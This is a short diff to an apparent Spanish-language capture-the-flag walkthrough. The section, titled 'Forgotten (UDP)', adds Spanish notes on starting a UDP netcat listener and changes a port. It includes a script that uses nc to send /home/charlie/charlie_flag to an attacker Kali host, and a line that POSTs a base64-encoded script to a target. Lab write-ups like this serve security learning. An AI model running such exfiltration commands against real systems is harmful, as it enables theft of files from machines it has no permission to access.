@@ -80,15 +80,20 @@ httpx -m POST -d user 'bob' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 
 ## 3. Forgotten (UDP)
 
+📍 **Primero el listener, sin salir todavía** (`nc -u -l -p` sin `-v` no imprime nada, pero ya
+está escuchando — no es que se cuelgue):
+
 ```bash
 nc -u -l -p 4444
 ```
+
+📍 **En otra pestaña**, con el listener de arriba ya corriendo:
 
 ```bash
 cat > ex.sh << 'EOF'
 #!/bin/sh
 KALI_IP="10.168.192.2"
-KALI_PORT=80
+KALI_PORT=4444
 nc -u -w 3 "$KALI_IP" "$KALI_PORT" < /home/charlie/charlie_flag
 EOF
 
